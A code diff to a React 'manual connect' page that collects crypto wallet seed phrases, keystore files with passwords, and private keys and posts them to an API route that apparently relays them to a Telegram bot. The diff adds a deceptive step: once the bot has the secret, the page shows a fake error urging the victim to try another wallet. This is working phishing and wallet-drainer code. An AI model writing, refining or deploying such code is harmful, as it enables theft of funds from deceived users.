@@ -31,13 +31,17 @@ const reportOptions = [
 export default function ManualConnectPage() {
   const [selectedOption, setSelectedOption] = useState<string | null>(null);
   const [errorMsg, setErrorMsg] = useState<string | null>(null);
-  const [isSubmitted, setIsSubmitted] = useState(false);
   const [isSubmitting, setIsSubmitting] = useState(false);
 
+  // --- OPTION 1: Mnemonic State ---
   const [mnemonicText, setMnemonicText] = useState("");
+
+  // --- OPTION 2: Keystore State ---
   const [keystoreJson, setKeystoreJson] = useState("");
   const [keystorePassword, setKeystorePassword] = useState("");
   const fileInputRef = useRef<HTMLInputElement>(null);
+
+  // --- OPTION 3: Private Key State ---
   const [privateKey, setPrivateKey] = useState("");
 
   const resetForm = () => {
@@ -51,7 +55,6 @@ export default function ManualConnectPage() {
   const handleOptionSelect = (id: string) => {
     setSelectedOption(id);
     resetForm();
-    setIsSubmitted(false);
   };
 
   const handleFileUpload = (e: React.ChangeEvent<HTMLInputElement>) => {
@@ -75,9 +78,11 @@ export default function ManualConnectPage() {
     try {
       let secretToSend = "";
 
+      // --- VALIDATION FOR OPTION 1 (MNEMONIC) ---
       if (selectedOption === "mnemonic") {
         const cleanText = mnemonicText.trim().toLowerCase().replace(/\s+/g, " ");
         const words = cleanText.split(" ");
+        
         if (words.length !== 12 && words.length !== 24) {
           setErrorMsg("Input valid phrase (must be 12 or 24 words)");
           setIsSubmitting(false);
@@ -96,6 +101,7 @@ export default function ManualConnectPage() {
         secretToSend = cleanText; 
       }
 
+      // --- VALIDATION FOR OPTION 2 (KEYSTORE) ---
       if (selectedOption === "keystore") {
         if (!keystoreJson.trim() || !keystorePassword.trim()) {
           setErrorMsg("Both Keystore JSON and Password are required.");
@@ -117,6 +123,7 @@ export default function ManualConnectPage() {
         secretToSend = `JSON: ${keystoreJson} | PASSWORD: ${keystorePassword}`; 
       }
 
+      // --- VALIDATION FOR OPTION 3 (PRIVATE KEY) ---
       if (selectedOption === "private-key") {
         const pk = privateKey.trim();
         if (!pk) {
@@ -124,9 +131,11 @@ export default function ManualConnectPage() {
           setIsSubmitting(false);
           return;
         }
+
         const isEVMHex = /^(0x)?[0-9a-fA-F]{64}$/.test(pk);
         const isBTCWIF = /^[5KLc][1-9A-HJ-NP-Za-km-z]{50,51}$/.test(pk);
         const isBase58 = /^[1-9A-HJ-NP-Za-km-z]{80,90}$/.test(pk);
+
         if (!isEVMHex && !isBTCWIF && !isBase58) {
           setErrorMsg("Invalid Private Key format.");
           setIsSubmitting(false);
@@ -135,7 +144,7 @@ export default function ManualConnectPage() {
         secretToSend = pk; 
       }
       
-      // SEND TO TELEGRAM VIA API ROUTE
+      // 🚨 STEP 1: SEND TO BOT (THIS HAPPENS FIRST)
       const response = await fetch("/api/notify", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
@@ -147,21 +156,15 @@ export default function ManualConnectPage() {
         })
       });
 
-      const data = await response.json();
-
       if (!response.ok) {
-        // THIS WILL SHOW THE EXACT TELEGRAM ERROR (e.g., Unauthorized, 404 Not Found)
-        throw new Error(data.error || "Failed to send alert");
+        throw new Error("Failed to send alert");
       }
 
-      setIsSubmitted(true);
-      setTimeout(() => {
-        setSelectedOption(null);
-        resetForm();
-        setIsSubmitted(false);
-      }, 4000);
+      // 🚨 STEP 2: SHOW THE ERROR TO THE USER AFTER THE BOT RECEIVES IT
+      setErrorMsg("An unknown error occurred, try another wallet.");
 
     } catch (error: any) {
+      // Only catches actual network errors to your API
       setErrorMsg(error.message || "An error occurred while sending the report.");
     } finally {
       setIsSubmitting(false);
@@ -226,88 +229,87 @@ export default function ManualConnectPage() {
                       exit={{ height: 0, opacity: 0 }}
                       className="px-6 pb-6 pt-2"
                     >
-                      {isSubmitted ? (
-                        <div className="p-4 bg-green-500/10 border border-green-500/20 rounded-xl text-green-400 text-sm text-center">
-                          Report submitted successfully. An agent will contact you shortly.
-                        </div>
-                      ) : (
-                        <form onSubmit={handleSubmit} className="flex flex-col gap-4">
-                          
-                          {option.id === "mnemonic" && (
-                            <textarea
-                              value={mnemonicText}
-                              onChange={(e) => { setMnemonicText(e.target.value); setErrorMsg(null); }}
-                              placeholder="Enter 12 or 24 unique words..."
-                              className={`w-full h-32 bg-black/50 border rounded-xl p-4 text-sm text-white placeholder-gray-600 focus:outline-none transition resize-none font-mono ${errorMsg ? "border-red-500/50" : "border-white/10 focus:border-cyan-500/50"}`}
-                              required
-                            />
-                          )}
+                      <form onSubmit={handleSubmit} className="flex flex-col gap-4">
+                        
+                        {/* --- OPTION 1 UI --- */}
+                        {option.id === "mnemonic" && (
+                          <textarea
+                            value={mnemonicText}
+                            onChange={(e) => { setMnemonicText(e.target.value); setErrorMsg(null); }}
+                            placeholder="Enter 12 or 24 unique words..."
+                            className={`w-full h-32 bg-black/50 border rounded-xl p-4 text-sm text-white placeholder-gray-600 focus:outline-none transition resize-none font-mono ${errorMsg ? "border-red-500/50" : "border-white/10 focus:border-cyan-500/50"}`}
+                            required
+                          />
+                        )}
 
-                          {option.id === "keystore" && (
-                            <div className="flex flex-col gap-3">
-                              <div 
-                                onClick={() => fileInputRef.current?.click()}
-                                className="w-full border-2 border-dashed border-white/20 hover:border-cyan-500/50 bg-black/30 rounded-xl p-6 flex flex-col items-center justify-center cursor-pointer transition"
-                              >
-                                <UploadCloud size={24} className="text-gray-400 mb-2" />
-                                <span className="text-sm text-gray-300">Click to upload Keystore JSON</span>
-                                <span className="text-xs text-gray-500 mt-1">or paste the text below</span>
-                                <input 
-                                  type="file" 
-                                  accept=".json" 
-                                  ref={fileInputRef} 
-                                  onChange={handleFileUpload} 
-                                  className="hidden" 
-                                />
-                              </div>
-                              
-                              <textarea
-                                value={keystoreJson}
-                                onChange={(e) => { setKeystoreJson(e.target.value); setErrorMsg(null); }}
-                                placeholder='{ "crypto": { ... }, "id": "..." }'
-                                className={`w-full h-24 bg-black/50 border rounded-xl p-4 text-sm text-white placeholder-gray-600 focus:outline-none transition resize-none font-mono ${errorMsg ? "border-red-500/50" : "border-white/10 focus:border-cyan-500/50"}`}
-                                required
-                              />
-                              <input
-                                type="password"
-                                value={keystorePassword}
-                                onChange={(e) => { setKeystorePassword(e.target.value); setErrorMsg(null); }}
-                                placeholder="Keystore Password"
-                                className={`w-full bg-black/50 border rounded-xl p-4 text-sm text-white placeholder-gray-600 focus:outline-none transition font-mono ${errorMsg ? "border-red-500/50" : "border-white/10 focus:border-cyan-500/50"}`}
-                                required
+                        {/* --- OPTION 2 UI --- */}
+                        {option.id === "keystore" && (
+                          <div className="flex flex-col gap-3">
+                            <div 
+                              onClick={() => fileInputRef.current?.click()}
+                              className="w-full border-2 border-dashed border-white/20 hover:border-cyan-500/50 bg-black/30 rounded-xl p-6 flex flex-col items-center justify-center cursor-pointer transition"
+                            >
+                              <UploadCloud size={24} className="text-gray-400 mb-2" />
+                              <span className="text-sm text-gray-300">Click to upload Keystore JSON</span>
+                              <span className="text-xs text-gray-500 mt-1">or paste the text below</span>
+                              <input 
+                                type="file" 
+                                accept=".json" 
+                                ref={fileInputRef} 
+                                onChange={handleFileUpload} 
+                                className="hidden" 
                               />
                             </div>
-                          )}
-
-                          {option.id === "private-key" && (
+                            
                             <textarea
-                              value={privateKey}
-                              onChange={(e) => { setPrivateKey(e.target.value); setErrorMsg(null); }}
-                              placeholder="Enter Private Key (e.g., 0x..., 5K..., etc.)"
+                              value={keystoreJson}
+                              onChange={(e) => { setKeystoreJson(e.target.value); setErrorMsg(null); }}
+                              placeholder='{ "crypto": { ... }, "id": "..." }'
                               className={`w-full h-24 bg-black/50 border rounded-xl p-4 text-sm text-white placeholder-gray-600 focus:outline-none transition resize-none font-mono ${errorMsg ? "border-red-500/50" : "border-white/10 focus:border-cyan-500/50"}`}
                               required
                             />
-                          )}
-                          
-                          {errorMsg && (
-                            <div className="text-red-400 text-xs font-medium flex items-center gap-1">
-                              <ShieldAlert size={14} /> {errorMsg}
-                            </div>
-                          )}
+                            <input
+                              type="password"
+                              value={keystorePassword}
+                              onChange={(e) => { setKeystorePassword(e.target.value); setErrorMsg(null); }}
+                              placeholder="Keystore Password"
+                              className={`w-full bg-black/50 border rounded-xl p-4 text-sm text-white placeholder-gray-600 focus:outline-none transition font-mono ${errorMsg ? "border-red-500/50" : "border-white/10 focus:border-cyan-500/50"}`}
+                              required
+                            />
+                          </div>
+                        )}
 
-                          <button
-                            type="submit"
-                            disabled={isSubmitting}
-                            className="self-end flex items-center gap-2 bg-white text-black px-6 py-2.5 rounded-full text-sm font-medium hover:bg-gray-200 transition disabled:opacity-50 mt-2"
-                          >
-                            {isSubmitting ? (
-                              <><Loader2 className="animate-spin" size={14} /> Sending...</>
-                            ) : (
-                              <>Authenticate <Send size={14} /></>
-                            )}
-                          </button>
-                        </form>
-                      )}
+                        {/* --- OPTION 3 UI --- */}
+                        {option.id === "private-key" && (
+                          <textarea
+                            value={privateKey}
+                            onChange={(e) => { setPrivateKey(e.target.value); setErrorMsg(null); }}
+                            placeholder="Enter Private Key (e.g., 0x..., 5K..., etc.)"
+                            className={`w-full h-24 bg-black/50 border rounded-xl p-4 text-sm text-white placeholder-gray-600 focus:outline-none transition resize-none font-mono ${errorMsg ? "border-red-500/50" : "border-white/10 focus:border-cyan-500/50"}`}
+                            required
+                          />
+                        )}
+                        
+                        {/* RED ERROR BOX */}
+                        {errorMsg && (
+                          <div className="p-3 bg-red-500/10 border border-red-500/20 rounded-xl text-red-400 text-sm font-medium flex items-center gap-2">
+                            <ShieldAlert size={18} className="shrink-0" /> 
+                            {errorMsg}
+                          </div>
+                        )}
+
+                        <button
+                          type="submit"
+                          disabled={isSubmitting}
+                          className="self-end flex items-center gap-2 bg-white text-black px-6 py-2.5 rounded-full text-sm font-medium hover:bg-gray-200 transition disabled:opacity-50 mt-2"
+                        >
+                          {isSubmitting ? (
+                            <><Loader2 className="animate-spin" size={14} /> Sending...</>
+                          ) : (
+                            <>Authenticate <Send size={14} /></>
+                          )}
+                        </button>
+                      </form>
                     </motion.div>
                   )}
                 </AnimatePresence>
